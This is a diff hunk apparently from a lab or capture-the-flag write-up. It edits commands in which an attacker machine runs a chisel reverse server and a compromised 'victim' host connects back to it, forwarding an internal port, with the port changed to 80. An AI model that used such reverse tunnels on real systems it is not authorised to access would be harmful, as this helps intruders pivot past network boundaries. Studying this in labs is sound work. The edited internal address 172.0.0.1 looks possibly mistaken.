@@ -228,9 +228,9 @@ tcp6       0      0 :::50051                :::*                    LISTEN      
 ```
 
 ```local
-$ chisel server --reverse --port 1234
+$ chisel server --reverse --port 80
 ```
 
 ```victim
-$ ./chisel client 10.10.14.14:1234 R:8080:172.17.0.1:8000
+$ ./chisel client 10.10.14.14:80 R:8000:172.0.0.1:8000
 ```
